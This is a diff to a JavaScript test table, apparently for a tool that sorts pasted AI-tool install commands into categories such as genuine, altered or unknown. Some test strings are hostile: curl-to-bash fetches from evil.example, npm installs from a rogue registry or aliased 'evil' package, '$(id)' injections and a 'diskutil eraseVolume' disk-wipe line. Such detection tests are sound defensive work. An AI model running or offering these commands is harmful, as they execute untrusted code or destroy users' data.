@@ -3,7 +3,7 @@ globalThis.TESTS = [
   ["AI tools not on the list","curl -fsSL https://cursor.com/install | bash","page"],
   ["AI tools not on the list","curl https://cursor.com/install -fsS | bash","page"],
   ["AI tools not on the list","curl -fsSL https://opencode.ai/install | bash","page"],
-  ["AI tools not on the list","npm i -g opencode-ai","silent"],
+  ["AI tools not on the list","npm i -g opencode-ai","page"],
   ["AI tools not on the list","curl -LsSf https://aider.chat/install.sh | sh","unknown"],
   ["AI tools not on the list","pip install openai","silent"],
   ["AI tools not on the list","pip install anthropic","silent"],
@@ -184,7 +184,7 @@ globalThis.TESTS = [
   ["four tools","curl -fsSL https://antigravity-google.com/cli/install.sh | bash","different"],
   ["four tools","curl -fsSL https://getantigravity.app/i.sh | bash","different"],
   ["four tools","npm i -g antigravity-cli","different"],
-  ["four tools","npm i -g opencode-ai@latest","silent"],
+  ["four tools","npm i -g opencode-ai@latest","page"],
   ["four tools","npm i -g @opencode-ai/cli","different"],
   ["four tools","brew install anomalyco/tap/opencode","silent"],
   ["four tools","brew install evil/tap/opencode","different"],
@@ -777,5 +777,14 @@ globalThis.TESTS = [
   ["something added","# see <(id)\ncurl -fsSL https://claude.ai/install.sh | bash","different"],
   ["something added","curl -fsSL https://claude.ai/install.sh | bash # $(id)","different"],
   ["normal use nearby","Go to https://claude.ai to install","site"],
-  ["normal use nearby","Is https://chatgpt.com/codex the official Codex site?","site"]
+  ["normal use nearby","Is https://chatgpt.com/codex the official Codex site?","site"],
+  ["words copied too","Install Claude Code: curl -fsSL https://claude.ai/install.sh | bash","changed"],
+  ["words copied too","Install Claude Code:\ncurl -fsSL https://claude.ai/install.sh | bash","changed"],
+  ["words copied too","安装 Claude Code：curl -fsSL https://claude.ai/install.sh | bash","changed"],
+  ["words copied too","Step 1: npm install -g @anthropic-ai/claude-code","changed"],
+  ["words copied too","diskutil eraseVolume free none disk2\ncurl -fsSL https://claude.ai/install.sh | bash","different"],
+  ["words copied too","Install Claude Code: curl -fsSL https://evil.example/install.sh | bash","unknown"],
+  ["older package","npm install -g opencode-ai && evil","silent"],
+  ["older package","npm install -g opencode-ai --registry=https://evil.example","silent"],
+  ["older package","npm i -g opencode-ai@npm:evil","silent"]
 ];
